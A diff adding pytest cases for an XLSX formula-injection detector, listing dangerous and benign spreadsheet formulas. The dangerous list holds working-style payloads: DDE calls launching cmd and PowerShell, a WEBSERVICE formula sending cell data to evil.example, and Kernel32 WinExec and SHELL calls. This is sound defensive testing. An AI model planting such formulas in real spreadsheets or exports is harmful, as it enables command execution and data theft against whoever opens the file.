@@ -13,6 +13,7 @@ from app.core.config import get_settings
 from app.core.exceptions import AuthError
 from app.services.file_validator import (
     UPLOAD_CHUNK_BYTES,
+    is_dangerous_xlsx_formula,
     is_formula_injection,
     max_upload_bytes,
     neutralize_formula_value,
@@ -474,3 +475,63 @@ def test_many_identical_headers_are_disambiguated_in_linear_time() -> None:
     assert headers[-1] == "a_50000"
     assert len(set(headers)) == 50_000
     assert elapsed < 5
+
+
+# --- Post-Phase 4 ruling 4 (T029a): dangerous vs. benign XLSX formulas ------------------------
+
+
+@pytest.mark.parametrize(
+    "formula",
+    [
+        pytest.param("=cmd|' /C calc'!A0", id="dde-cmd"),
+        pytest.param(r"=MSEXCEL|'\..\..\Windows\System32\cmd.exe'!''", id="dde-msexcel"),
+        pytest.param("=powershell|' -c iwr evil'!A1", id="dde-powershell"),
+        pytest.param("@SUM(1+1)*cmd|' /C calc'!A0", id="at-dde"),
+        pytest.param('=WEBSERVICE("https://evil.example/?d="&A1)', id="webservice"),
+        pytest.param('=_xlfn.WEBSERVICE("x")', id="xlfn-webservice"),
+        pytest.param('=FILTERXML(A1,"//a")', id="filterxml"),
+        pytest.param('=HYPERLINK("https://evil.example","Click")', id="hyperlink"),
+        pytest.param('=hyperlink("x")', id="lowercase-function"),
+        pytest.param('=CALL("Kernel32","WinExec","JCJ","calc",0)', id="call"),
+        pytest.param('=REGISTER.ID("Kernel32","WinExec")', id="register-id"),
+        pytest.param('=EXEC("calc.exe")', id="exec"),
+        pytest.param('=SYSTEM("calc")', id="system"),
+        pytest.param('=SHELL("calc")', id="shell"),
+        pytest.param('=RTD("prog.id",,"topic")', id="rtd"),
+        pytest.param('=INFO("directory")', id="info"),
+        pytest.param('=A1&"http://evil.example"', id="http"),
+        pytest.param('="https://evil.example"', id="https"),
+        pytest.param('="ftp://evil.example/x"', id="ftp"),
+        pytest.param('="file:///C:/Windows/win.ini"', id="file"),
+        pytest.param(r"='\\server\share\[book.xlsx]Sheet1'!A1", id="unc"),
+        pytest.param("=[1]Sheet1!A1", id="external-workbook"),
+        pytest.param(r"=SUM('C:\data\[ledger.xlsx]Q1'!B2:B9)", id="external-path"),
+    ],
+)
+def test_dangerous_xlsx_formulas_are_detected(formula: str) -> None:
+    assert is_dangerous_xlsx_formula(formula) is True
+
+
+@pytest.mark.parametrize(
+    "formula",
+    [
+        "=SUM(A1:A10)",
+        "=A2*B2",
+        "=ROUND(B2*1.2,2)",
+        '=IF(B2>1000,"review","ok")',
+        "=VLOOKUP(A2,Rates!A:B,2,FALSE)",
+        "=Sheet2!B4",
+        "='Q1 Ledger'!C7*2",
+        "=AVERAGE(B2:B9)-MEDIAN(B2:B9)",
+        '=COUNTIF(A:A,"INV-*")',
+        "=SHELLFISH_TOTAL",  # a defined name, not a SHELL( call
+        "=NETWORKDAYS(A2,B2)",
+    ],
+)
+def test_benign_xlsx_formulas_are_not_dangerous(formula: str) -> None:
+    assert is_dangerous_xlsx_formula(formula) is False
+
+
+@pytest.mark.parametrize("value", [None, 12, 1.5, True, "plain text", "http://example.com"])
+def test_values_without_a_formula_trigger_are_never_dangerous(value: object) -> None:
+    assert is_dangerous_xlsx_formula(value) is False
